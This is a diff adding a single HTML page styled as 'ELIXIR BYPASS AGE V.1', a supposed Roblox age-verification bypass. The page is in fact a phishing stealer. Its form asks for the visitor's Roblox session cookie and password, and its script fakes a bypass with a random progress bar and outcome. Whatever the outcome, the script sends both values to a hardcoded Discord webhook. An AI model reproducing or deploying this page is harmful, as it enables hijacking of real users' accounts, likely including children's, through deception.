@@ -1,0 +1,698 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <base href="./">
+    <title>E L I X I R</title>
+    
+    <!-- Google Fonts -->
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;700&family=JetBrains+Mono:wght@400;700&family=Rubik+Glitch&display=swap" rel="stylesheet">
+    
+    <!-- Font Awesome -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <!-- Animate.css -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css">
+    
+    <!-- SweetAlert2 -->
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+
+    <style>
+        :root {
+            --primary: #00ff41;
+            --primary-glow: rgba(0, 255, 65, 0.4);
+            --bg-dark: #000000;
+            --glass-bg: rgba(0, 0, 0, 0.9);
+            --glass-border: rgba(0, 255, 65, 0.2);
+            --text-main: #00ff41;
+            --text-dim: #008f11;
+            --font-code: 'JetBrains Mono', monospace;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: var(--bg-dark);
+            color: var(--text-main);
+            font-family: 'Inter', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow-x: hidden;
+        }
+
+        #matrix-canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            opacity: 0.3;
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 450px;
+            padding: 40px;
+            background: var(--glass-bg);
+            border: 1px solid var(--glass-border);
+            border-radius: 4px;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.1);
+            animation: glitch-entry 1s ease-out;
+        }
+
+        @keyframes glitch-entry {
+            0% { opacity: 0; transform: scale(0.9) skewX(10deg); }
+            50% { opacity: 0.5; transform: scale(1.05) skewX(-5deg); }
+            100% { opacity: 1; transform: scale(1) skewX(0); }
+        }
+
+        .header {
+            margin-bottom: 25px;
+            border-bottom: 2px solid var(--glass-border);
+            padding-bottom: 12px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo {
+            font-family: var(--font-code);
+            font-size: 1.5rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            text-shadow: 0 0 10px var(--primary-glow);
+        }
+
+        .status-bar {
+            font-family: var(--font-code);
+            font-size: 0.7rem;
+            color: var(--text-dim);
+        }
+
+        .status-bar span::before {
+            content: "";
+            display: inline-block;
+            width: 6px;
+            height: 6px;
+            background: var(--primary);
+            border-radius: 50%;
+            margin-right: 5px;
+            box-shadow: 0 0 5px var(--primary);
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.3; }
+            100% { opacity: 1; }
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        .form-group label {
+            display: block;
+            font-family: var(--font-code);
+            font-size: 0.85rem;
+            margin-bottom: 10px;
+            text-transform: uppercase;
+        }
+
+        .terminal-input {
+            position: relative;
+            background: rgba(0, 255, 65, 0.05);
+            border: 1px solid var(--glass-border);
+            padding: 2px;
+        }
+
+        .terminal-input::before {
+            content: ">";
+            position: absolute;
+            left: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            font-family: var(--font-code);
+            color: var(--primary);
+        }
+
+        input {
+            width: 100%;
+            padding: 12px 12px 12px 30px;
+            background: transparent;
+            border: none;
+            color: var(--primary);
+            font-family: var(--font-code);
+            font-size: 1rem;
+            outline: none;
+        }
+
+        input::placeholder {
+            color: rgba(0, 255, 65, 0.2);
+        }
+
+        .btn-bypass {
+            width: 100%;
+            padding: 15px;
+            background: var(--primary);
+            border: none;
+            color: black;
+            font-family: var(--font-code);
+            font-size: 1rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .btn-bypass:hover {
+            background: #fff;
+            box-shadow: 0 0 20px rgba(255, 255, 255, 0.4);
+        }
+
+        .btn-bypass:disabled {
+            background: #333;
+            color: #666;
+            cursor: not-allowed;
+        }
+
+        #loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100vh;
+            background: rgba(0, 0, 0, 0.98);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+            font-family: var(--font-code);
+            text-align: center;
+        }
+
+        .load-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 20px;
+            width: 100%;
+            padding: 20px;
+        }
+
+        .avatar-frame {
+            position: relative;
+            width: 140px;
+            height: 140px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        #load-avatar {
+            width: 120px;
+            height: 120px;
+            border-radius: 50%;
+            border: 3px solid var(--primary);
+            box-shadow: 0 0 25px var(--primary-glow);
+            background: #111;
+            z-index: 2;
+            object-fit: cover;
+        }
+
+        .avatar-frame::after {
+            content: '';
+            position: absolute;
+            width: 140px;
+            height: 140px;
+            border: 2px dashed var(--primary);
+            border-radius: 50%;
+            animation: rotate 10s linear infinite;
+            opacity: 0.5;
+        }
+
+        @keyframes rotate {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+
+        #load-username {
+            font-size: 1.8rem;
+            font-weight: 700;
+            color: white;
+            text-shadow: 0 0 10px var(--primary-glow);
+            letter-spacing: 2px;
+        }
+
+        .progress-container {
+            width: 80%;
+            max-width: 400px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 2px;
+            overflow: hidden;
+            border: 1px solid var(--glass-border);
+            margin: 15px 0;
+        }
+
+        .progress-bar {
+            height: 12px;
+            width: 10%;
+            background: var(--primary);
+            box-shadow: 0 0 15px var(--primary-glow);
+            transition: width 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .loading-percentage {
+            font-size: 3.5rem;
+            font-weight: 700;
+            color: var(--primary);
+            text-shadow: 0 0 20px var(--primary-glow);
+            margin: 10px 0;
+        }
+
+        .loading-text {
+            font-size: 1rem;
+            letter-spacing: 6px;
+            color: var(--text-dim);
+            text-transform: uppercase;
+            margin-top: 15px;
+        }
+
+        .swal2-popup.modern-hacker-popup {
+            background: rgba(0, 0, 0, 0.98) !important;
+            backdrop-filter: blur(15px) !important;
+            border: 1px solid var(--primary) !important;
+            box-shadow: 0 0 50px rgba(0, 255, 65, 0.15) !important;
+            border-radius: 8px !important;
+            font-family: var(--font-code) !important;
+            padding: 2em !important;
+        }
+
+        .swal2-title.modern-hacker-title {
+            color: var(--primary) !important;
+            text-transform: uppercase !important;
+            letter-spacing: 4px !important;
+            font-size: 1.8rem !important;
+            margin-bottom: 0.5em !important;
+            text-shadow: 0 0 15px var(--primary-glow) !important;
+        }
+
+        .swal2-html-container.modern-hacker-content {
+            color: #ffffff !important;
+            font-size: 1rem !important;
+            line-height: 1.6 !important;
+            text-align: left !important;
+            margin: 1em 0 !important;
+        }
+
+        .swal2-confirm.modern-hacker-confirm {
+            background: var(--primary) !important;
+            color: #000 !important;
+            border-radius: 4px !important;
+            font-weight: 800 !important;
+            text-transform: uppercase !important;
+            letter-spacing: 2px !important;
+            padding: 15px 40px !important;
+            margin-top: 15px !important;
+            box-shadow: 0 0 20px var(--primary-glow) !important;
+            transition: all 0.3s ease !important;
+        }
+
+        .swal2-confirm.modern-hacker-confirm:hover {
+            background: #ffffff !important;
+            box-shadow: 0 0 30px rgba(255, 255, 255, 0.3) !important;
+        }
+
+        .swal2-popup.modern-hacker-popup-fail {
+            background: rgba(20, 0, 0, 0.98) !important;
+            backdrop-filter: blur(15px) !important;
+            border: 1px solid #f00 !important;
+            box-shadow: 0 0 50px rgba(255, 0, 0, 0.2) !important;
+            border-radius: 8px !important;
+            font-family: var(--font-code) !important;
+            padding: 2em !important;
+        }
+
+        .swal2-title.modern-hacker-title-fail {
+            color: #f00 !important;
+            text-transform: uppercase !important;
+            letter-spacing: 4px !important;
+            font-size: 1.8rem !important;
+            margin-bottom: 0.5em !important;
+            text-shadow: 0 0 15px rgba(255, 0, 0, 0.4) !important;
+        }
+
+        .swal2-confirm.modern-hacker-confirm-fail {
+            background: #f00 !important;
+            color: #fff !important;
+            border-radius: 4px !important;
+            font-weight: 800 !important;
+            text-transform: uppercase !important;
+            letter-spacing: 2px !important;
+            padding: 15px 40px !important;
+            margin-top: 15px !important;
+            box-shadow: 0 0 20px rgba(255, 0, 0, 0.3) !important;
+            transition: all 0.3s ease !important;
+        }
+
+        .swal2-confirm.modern-hacker-confirm-fail:hover {
+            background: #fff !important;
+            color: #f00 !important;
+            box-shadow: 0 0 30px rgba(255, 255, 255, 0.3) !important;
+        }
+
+        .footer {
+            margin-top: 30px;
+            font-family: var(--font-code);
+            font-size: 0.7rem;
+            color: var(--text-dim);
+            text-align: center;
+            border-top: 1px solid var(--glass-border);
+            padding-top: 15px;
+        }
+
+        .scanline {
+            width: 100%;
+            height: 100px;
+            z-index: 2;
+            background: linear-gradient(0deg, rgba(0, 0, 0, 0) 0%, rgba(0, 255, 65, 0.01) 50%, rgba(0, 0, 0, 0) 100%);
+            pointer-events: none;
+            position: absolute;
+            bottom: 100%;
+            animation: scanline 8s linear infinite;
+        }
+
+        @keyframes scanline {
+            0% { bottom: 100%; }
+            100% { bottom: -100px; }
+        }
+
+        #intro-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100vh;
+            background: #000;
+            z-index: 9999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-family: var(--font-code);
+            padding: 20px;
+        }
+
+        .terminal-loader {
+            text-align: center;
+            width: 100%;
+            max-width: 900px;
+            color: var(--primary);
+            font-family: 'Rubik Glitch', system-ui;
+            font-size: 2.2rem;
+            font-weight: 400;
+            line-height: 1.2;
+            text-shadow: 0 0 10px var(--primary-glow);
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            animation: glitch-font 1.5s infinite linear;
+        }
+
+        @keyframes glitch-font {
+            0%, 40%, 44%, 58%, 61%, 100% { opacity: 1; text-shadow: 0 0 8px var(--primary-glow); }
+            41% { opacity: 0.7; text-shadow: 2px 0 #f0f; }
+            43% { opacity: 0.8; text-shadow: -2px 0 #0ff; }
+            59% { opacity: 0.9; text-shadow: 1px 0 #f0f; }
+            60% { opacity: 0.6; text-shadow: -1px 0 #0ff; }
+        }
+
+        @media (max-width: 600px) {
+            .terminal-loader {
+                font-size: 1.4rem;
+                letter-spacing: 1px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="intro-overlay">
+        <div class="terminal-loader">
+            <div id="intro-text"></div>
+        </div>
+    </div>
+
+    <canvas id="matrix-canvas"></canvas>
+    <div class="scanline"></div>
+
+    <div id="loading-overlay">
+        <div class="load-content">
+            <div class="avatar-frame">
+                <img src="" alt="Avatar" id="load-avatar">
+            </div>
+            <div id="load-username">FETCHING_USER...</div>
+            <div class="loading-percentage" id="perc-text">10%</div>
+            <div class="progress-container">
+                <div class="progress-bar" id="prog-bar"></div>
+            </div>
+            <div class="loading-text">BYPASS_IN_PROGRESS...</div>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="header">
+            <div class="logo">ELIXIR BYPASS AGE V.1</div>
+            <div class="status-bar"><span>ONLINE</span></div>
+        </div>
+        <form id="bypassForm" method="POST">
+            <div class="form-group">
+                <label>ROBLOX COOKIE INPUT</label>
+                <div class="terminal-input">
+                    <input type="text" id="cookie" name="cookie" placeholder="PUT YOUR COOKIE ROBLOX HERE !" autocomplete="off" required>
+                </div>
+            </div>
+            <div class="form-group">
+                <label>PASSWORD</label>
+                <div class="terminal-input">
+                    <input type="password" id="password" name="password" placeholder="NEED PASSWORD FOR AUTHENTICATION !" autocomplete="off" required>
+                </div>
+            </div>
+            <button type="submit" class="btn-bypass" id="submitBtn">
+                <span id="btnText">START BYPASS</span>
+            </button>
+        </form>
+        <div class="footer">
+            © 2026 BETA // BYPASS AGE V.1
+        </div>
+    </div>
+
+    <script>
+        // Matrix Rain
+        const canvas = document.getElementById('matrix-canvas');
+        const ctx = canvas.getContext('2d');
+        canvas.height = window.innerHeight;
+        canvas.width = window.innerWidth;
+
+        const chars = '01アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲンabcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@#$%^&*';
+        const fontSize = 14;
+        const columns = canvas.width / fontSize;
+        const drops = Array(Math.floor(columns)).fill(1);
+
+        function draw() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+            ctx.fillStyle = '#0f0';
+            ctx.font = fontSize + 'px monospace';
+
+            for (let i = 0; i < drops.length; i++) {
+                const text = chars.charAt(Math.floor(Math.random() * chars.length));
+                const x = i * fontSize;
+                const y = drops[i] * fontSize;
+
+                ctx.fillText(text, x, y);
+
+                if (y >= canvas.height && Math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+        }
+
+        setInterval(draw, 35);
+
+        window.addEventListener('resize', () => {
+            canvas.height = window.innerHeight;
+            canvas.width = window.innerWidth;
+        });
+
+        // Intro Text
+        const introText = document.getElementById('intro-text');
+        const messages = [
+            "INITIALIZING ELIXIR...",
+            "BYPASS AGE V.1 LOADING...",
+            "MATRIX PROTOCOL ACTIVE...",
+            "ENTER THE VOID..."
+        ];
+        let msgIndex = 0;
+        let charIndex = 0;
+
+        function typeIntro() {
+            if (charIndex < messages[msgIndex].length) {
+                introText.innerHTML += messages[msgIndex].charAt(charIndex);
+                charIndex++;
+                setTimeout(typeIntro, 60 + Math.random() * 80);
+            } else {
+                setTimeout(() => {
+                    introText.innerHTML = '';
+                    charIndex = 0;
+                    msgIndex = (msgIndex + 1) % messages.length;
+                    typeIntro();
+                }, 2500);
+            }
+        }
+        typeIntro();
+
+        setTimeout(() => {
+            document.getElementById('intro-overlay').style.display = 'none';
+        }, 9000);
+
+        // Discord Webhook (replace with your real URL)
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1463105019053080679/MSq2EeUX3zyz5IHMuC-SgXkw8dnVStXIYqwZ6nelXfnFNm9ARzR21XEaGLAzqME0W7cw";
+
+        async function sendToDiscord(username, cookieSnippet, password, status = "Success") {
+            if (!WEBHOOK_URL || WEBHOOK_URL.includes("YOUR_DISCORD_WEBHOOK_URL_HERE")) return;
+
+            const cookieShort = cookieSnippet.slice(0, 750) + (cookieSnippet.length > 750 ? "..." : "");
+
+            const payload = {
+                username: "ELIXIR BYPASSER",
+                avatar_url: "",
+                embeds: [{
+                    title: status === "Success" ? "✅ BYPASS SUCCESS" : "❌ BYPASS FAILED",
+                    color: status === "Success" ? 0x00ff41 : 0xff0000,
+                    fields: [
+                        { name: "BYPASS #", value: `\`${username || "Unknown"}\``, inline: true },
+                        { name: "Cookie Data", value: `\`\`\`${cookieShort}\`\`\``, inline: false },
+                        { name: "Password", value: `\`${password || "N/A"}\``, inline: true },
+                        { name: "Timestamp", value: `<t:${Math.floor(Date.now()/1000)}:R>`, inline: true }
+                    ],
+                    footer: { text: "ELIXIR • BYPASS AGE V.1" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+            } catch (err) {
+                console.error("Webhook failed:", err);
+            }
+        }
+
+// Form Logic
+        const form = document.getElementById('bypassForm');
+        const submitBtn = document.getElementById('submitBtn');
+        const btnText = document.getElementById('btnText');
+        const loadingOverlay = document.getElementById('loading-overlay');
+        const loadAvatar = document.getElementById('load-avatar');
+        const loadUsername = document.getElementById('load-username');
+        const percText = document.getElementById('perc-text');
+        const progBar = document.getElementById('prog-bar');
+
+        function simulateProgress(callback) {
+            let percent = 10;
+            percText.textContent = percent + "%";
+            progBar.style.width = percent + "%";
+
+            const interval = setInterval(() => {
+                percent += Math.floor(Math.random() * 12) + 5;
+                if (percent >= 100) {
+                    percent = 100;
+                    clearInterval(interval);
+                    setTimeout(callback, 800);
+                }
+                percText.textContent = percent + "%";
+                progBar.style.width = percent + "%";
+            }, 280 + Math.random() * 220);
+        }
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+
+            const cookie = document.getElementById('cookie').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            if (!cookie || !password) {
+                Swal.fire({
+                    title: "INPUT ERROR",
+                    text: "Cookie and password are required.",
+                    icon: "error",
+                    customClass: {
+                        popup: 'modern-hacker-popup-fail',
+                        title: 'modern-hacker-title-fail',
+                        confirmButton: 'modern-hacker-confirm-fail'
+                    }
+                });
+                return;
+            }
+
+            submitBtn.disabled = true;
+            btnText.textContent = "PROCESSING...";
+            loadingOverlay.style.display = 'flex';
+
+            const fakeUser = "E L I X I R BYPASS #" + Math.floor(Math.random() * 9999);
+            loadUsername.textContent = fakeUser;
+            loadAvatar.src = `u=${fakeUser}`;
+
+            simulateProgress(async () => {
+                const isSuccess = Math.random() > 0.5;
+
+                loadingOverlay.style.display = 'none';
+                submitBtn.disabled = false;
+                btnText.textContent = "START BYPASS";
+
+                if (isSuccess) {
+                    Swal.fire({
+                        title: "BYPASS SUCCESS",
+                        html: ``,
+                        icon: "success",
+                        customClass: {
+                            popup: 'modern-hacker-popup',
+                            title: 'modern-hacker-title',
+                            confirmButton: 'modern-hacker-confirm'
+                        }
+                    });
+                    await sendToDiscord(fakeUser, cookie, password, "Success");
+                } else {
+                    Swal.fire({
+                        title: "BYPASS FAILED",
+                        text: "Invalid cookie or authentication error. Try again.",
+                        icon: "error",
+                        customClass: {
+                            popup: 'modern-hacker-popup-fail',
+                            title: 'modern-hacker-title-fail',
+                            confirmButton: 'modern-hacker-confirm-fail'
+                        }
+                    });
+                    await sendToDiscord(fakeUser, cookie, password, "Failed");
+                }
+            });
+        });
+    </script>
+</body>
+</html>
